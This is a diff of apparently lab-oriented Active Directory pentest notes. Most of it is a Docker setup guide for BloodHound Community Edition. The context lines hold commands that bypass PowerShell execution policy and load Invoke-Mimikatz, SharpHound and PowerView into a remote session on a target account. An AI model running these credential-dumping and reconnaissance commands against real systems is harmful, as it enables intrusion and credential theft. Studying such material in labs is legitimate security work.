@@ -1,3 +1,4 @@
+
 >>> Set-ExecutionPolicy
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
 
@@ -55,3 +56,52 @@ Copy-Item -ToSession $sess -Path .\Invoke-Mimikatz.ps1 -Destination C:\Users\svc
 
 
 Invoke-Command -Session $sess -ScriptBlock {hostname; whoami; ipconfig /all | Select-String 'IPv4'; Set-ExecutionPolicy Bypass -Scope Process -Force; Import-Module C:\Users\svc-alfresco\Sharphound.ps1 -Force; Import-Module C:\Users\svc-alfresco\PowerView.ps1 -Force; Import-Module C:\Users\svc-alfresco\Invoke-Mimikatz.ps1 -Force;}
+
+
+
+
+>>> 在Ubuntu中用docker部署bloodhound:
+sudo apt-get update
+sudo apt-get install -y ca-certificates curl
+sudo install -m 0755 -d /etc/apt/keyrings
+sudo curl -fsSL https://download.docker.com/linux/ubuntu/gpg -o /etc/apt/keyrings/docker.asc
+echo "deb [arch=$(dpkg --print-architecture) signed-by=/etc/apt/keyrings/docker.asc] https://download.docker.com/linux/ubuntu $(. /etc/os-release && echo $VERSION_CODENAME) stable" | sudo tee /etc/apt/sources.list.d/docker.list
+sudo apt-get update
+sudo apt-get install -y docker-ce docker-ce-cli containerd.io docker-compose-plugin
+sudo usermod -aG docker $USER
+
+docker version
+docker compose version
+
+用 Docker Compose 跑 BloodHound CE v9.10.1
+mkdir -p ~/bhce && cd ~/bhce
+curl -fsSL -o docker-compose.yml \
+  https://raw.githubusercontent.com/SpecterOps/BloodHound/main/examples/docker-compose/docker-compose.yml
+curl -fsSL -o .env.example \
+  https://raw.githubusercontent.com/SpecterOps/BloodHound/main/examples/docker-compose/.env.example
+cp .env.example .env
+
+
+>>> 編輯.env
+cd ~/bhce
+vi .env
+BLOODHOUND_TAG=9.10.1
+BLOODHOUND_HOST=0.0.0.0
+BLOODHOUND_PORT=8080
+POSTGRES_PASSWORD=換成強密碼
+NEO4J_SECRET=換成強密碼
+
+
+>>> docker pull鏡像
+docker compose pull
+docker compose up -d
+docker compose logs -f bloodhound
+
+>>> 找出初始密碼
+cd ~/bhce
+docker compose logs bloodhound | grep -i "password"
+  >>> 其間不停嘗試:
+    http://<這台VM的IP>:8080/ui/login
+  >>> web UI username及密碼:
+    username: admin
+    password: <初始密碼>
